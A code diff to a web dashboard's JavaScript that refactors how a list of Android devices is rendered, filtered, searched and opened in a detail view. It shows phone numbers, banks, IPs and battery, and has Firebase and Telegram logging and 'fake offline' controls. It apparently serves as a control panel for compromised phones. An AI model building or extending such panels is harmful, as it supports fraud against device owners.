@@ -379,7 +379,7 @@ body.desktop-mode .modal-box{border-radius:18px;max-width:420px;}
         <button class="global-btn danger" onclick="setAllFakeOffline(true)" id="btnAllOffline">All Offline</button>
         <button class="global-btn" style="color:var(--warn);border-color:rgba(255,176,32,.4);" onclick="resetDefaultStatus()" id="btnDefaultStatus">Default Status</button>
       </div>
-      <div class="search-container"><input type="text" id="searchInput" class="search-input" placeholder="🔍 Search Device ID, Number or Bank..." oninput="renderDevices()"></div>
+      <div class="search-container"><input type="text" id="searchInput" class="search-input" placeholder="🔍 Search Device ID, Number or Bank..." oninput="filterDevices()"></div>
       <div class="stats-bar">
         <div class="stat-item"><div class="label">TOTAL</div><div class="val" id="statTotal">0</div></div>
         <div class="stat-item"><div class="label">ONLINE</div><div class="val green" id="statOnline">0</div></div>
@@ -611,6 +611,9 @@ body.desktop-mode .modal-box{border-radius:18px;max-width:420px;}
 <script>
 const $ = id => document.getElementById(id);
 
+let allDevices = [];
+let currentFilter = 'all';
+
 // ===== WELCOME LOGIC =====
 let joinTabOpened = false, joinTimer = null, joinCountdown = 0;
 
@@ -685,7 +688,110 @@ function switchMainTab(tab) {
   let n = $('nav-' + tab);
   if(n) n.classList.add('active');
 }
+function closeView(id) {
+  $(id).classList.remove('active');
+}
 function logoutDb() { location.reload(); }
+
+// ===== DEVICE RENDER & FILTER =====
+function renderDevicesList() {
+  let list = $('deviceList');
+  if(!list) return;
+  
+  let filtered = allDevices.filter(d => {
+    if(currentFilter === 'online') return d.online;
+    if(currentFilter === 'offline') return !d.online;
+    return true; 
+  });
+
+  if (filtered.length === 0) {
+    list.innerHTML = `<div style="text-align:center;padding:40px;color:var(--muted);font-size:13px;">No devices found.</div>`;
+    return;
+  }
+
+  list.innerHTML = filtered.map(d => `
+    <div class="dev-card ${d.online ? 'online' : ''}" onclick="openDeviceDetails('${d.id}')">
+      <div class="card-top">
+        <div class="wifi-box ${d.online ? 'online' : 'offline'}">
+          <svg viewBox="0 0 24 24"><path d="M12 21L15.6 16.2C14.6 15.4 13.4 15 12 15S9.4 15.4 8.4 16.2L12 21M12 3C7.9 3 4.1 4.4 1.1 6.8L12 21L22.9 6.8C19.9 4.4 16.1 3 12 3Z"/></svg>
+        </div>
+        <div class="card-title">
+          <h3>${d.name}</h3>
+          <p>${d.id.slice(0,15)}</p>
+        </div>
+      </div>
+      <div class="card-stats-grid">
+        <div class="card-stat"><label>AND</label><div>${d.android}</div></div>
+        <div class="card-stat"><label>BAT</label><div><span class="bat-icon ${d.battery > 50 ? 'good' : d.battery > 20 ? 'warn' : 'bad'}"></span> ${d.batteryStr}</div></div>
+        <div class="card-stat"><label>NUM</label><div>${d.number}</div></div>
+        <div class="card-stat"><label>NET</label><div>${d.network}</div></div>
+      </div>
+      <div class="card-footer-bottom">
+        <div class="status-badge ${d.online ? 'online' : 'offline'}">
+          <div class="dot"></div> ${d.online ? 'Online' : 'Offline'}
+        </div>
+      </div>
+    </div>
+  `).join('');
+}
+
+function filterDevices() {
+  let q = $('searchInput').value.toLowerCase();
+  let filtered = allDevices.filter(d => d.name.toLowerCase().includes(q) || d.id.toLowerCase().includes(q) || d.number.includes(q));
+  // simple re-render logic
+  let list = $('deviceList');
+  if (filtered.length === 0) {
+    list.innerHTML = `<div style="text-align:center;padding:40px;color:var(--muted);font-size:13px;">No devices found.</div>`;
+    return;
+  }
+  list.innerHTML = filtered.map(d => `
+    <div class="dev-card ${d.online ? 'online' : ''}" onclick="openDeviceDetails('${d.id}')">
+      <div class="card-top">
+        <div class="wifi-box ${d.online ? 'online' : 'offline'}">
+          <svg viewBox="0 0 24 24"><path d="M12 21L15.6 16.2C14.6 15.4 13.4 15 12 15S9.4 15.4 8.4 16.2L12 21M12 3C7.9 3 4.1 4.4 1.1 6.8L12 21L22.9 6.8C19.9 4.4 16.1 3 12 3Z"/></svg>
+        </div>
+        <div class="card-title">
+          <h3>${d.name}</h3>
+          <p>${d.id.slice(0,15)}</p>
+        </div>
+      </div>
+      <div class="card-stats-grid">
+        <div class="card-stat"><label>AND</label><div>${d.android}</div></div>
+        <div class="card-stat"><label>BAT</label><div><span class="bat-icon ${d.battery > 50 ? 'good' : d.battery > 20 ? 'warn' : 'bad'}"></span> ${d.batteryStr}</div></div>
+        <div class="card-stat"><label>NUM</label><div>${d.number}</div></div>
+        <div class="card-stat"><label>NET</label><div>${d.network}</div></div>
+      </div>
+      <div class="card-footer-bottom">
+        <div class="status-badge ${d.online ? 'online' : 'offline'}">
+          <div class="dot"></div> ${d.online ? 'Online' : 'Offline'}
+        </div>
+      </div>
+    </div>
+  `).join('');
+}
+
+function setFilter(f, btn) {
+  currentFilter = f;
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  if(btn) btn.classList.add('active');
+  renderDevicesList();
+}
+
+function openDeviceDetails(id) {
+  let d = allDevices.find(x => x.id === id);
+  if(!d) return;
+  
+  $('detName').innerText = d.name;
+  $('detIdSubInfo').innerText = d.id;
+  $('detNum').innerText = d.number;
+  $('detNet').innerText = d.network;
+  $('detAndroid').innerText = d.android;
+  $('detBattery').innerText = d.batteryStr;
+  $('detIp').innerText = d.ip;
+  $('detStatus').innerText = d.online ? 'Online' : 'Offline';
+  
+  $('view-device').classList.add('active');
+}
 
 // ===== FIREBASE CONNECT LOGIC =====
 async function saveNewAccount() {
@@ -708,14 +814,7 @@ async function saveNewAccount() {
     if (keyInput) testUrl += `&auth=${encodeURIComponent(keyInput)}`;
     
     let res = await fetch(testUrl);
-    
-    let textData = await res.text();
-    let data;
-    try {
-      data = JSON.parse(textData);
-    } catch (err) {
-      throw new Error("Backend route not found. Please verify Vercel deployment.");
-    }
+    let data = await res.json();
     
     if (!res.ok || !data.ok) {
       throw new Error(data.error || "Permission Denied or Invalid URL");
@@ -724,7 +823,7 @@ async function saveNewAccount() {
     closeModal('addModal');
     toast("✅ Connected successfully!");
     
-    let allDevices = data.devices || [];
+    allDevices = data.devices || [];
     
     $('dashUrl').innerText = url.replace('https://','');
     $('dashStatus').innerText = `Connected • ${allDevices.length} devices`;
@@ -735,36 +834,7 @@ async function saveNewAccount() {
     $('statOnline').innerText = allDevices.filter(d => d.online).length;
     $('statOffline').innerText = allDevices.filter(d => !d.online).length;
 
-    // Render Device List
-    let list = $('deviceList');
-    if(allDevices.length === 0) {
-      list.innerHTML = `<div style="text-align:center;padding:40px;color:var(--muted);font-size:13px;">No devices found.</div>`;
-    } else {
-      list.innerHTML = allDevices.map(d => `
-        <div class="dev-card ${d.online ? 'online' : ''}">
-          <div class="card-top">
-            <div class="wifi-box ${d.online ? 'online' : 'offline'}">
-              <svg viewBox="0 0 24 24"><path d="M12 21L15.6 16.2C14.6 15.4 13.4 15 12 15S9.4 15.4 8.4 16.2L12 21M12 3C7.9 3 4.1 4.4 1.1 6.8L12 21L22.9 6.8C19.9 4.4 16.1 3 12 3Z"/></svg>
-            </div>
-            <div class="card-title">
-              <h3>${d.name}</h3>
-              <p>${d.id.slice(0,15)}</p>
-            </div>
-          </div>
-          <div class="card-stats-grid">
-            <div class="card-stat"><label>AND</label><div>${d.android}</div></div>
-            <div class="card-stat"><label>BAT</label><div><span class="bat-icon ${d.battery > 50 ? 'good' : d.battery > 20 ? 'warn' : 'bad'}"></span> ${d.batteryStr}</div></div>
-            <div class="card-stat"><label>NUM</label><div>${d.number}</div></div>
-            <div class="card-stat"><label>NET</label><div>${d.network}</div></div>
-          </div>
-          <div class="card-footer-bottom">
-            <div class="status-badge ${d.online ? 'online' : 'offline'}">
-              <div class="dot"></div> ${d.online ? 'Online' : 'Offline'}
-            </div>
-          </div>
-        </div>
-      `).join('');
-    }
+    renderDevicesList();
 
     // Send Log to Telegram
     fetch('/api/telegram', {
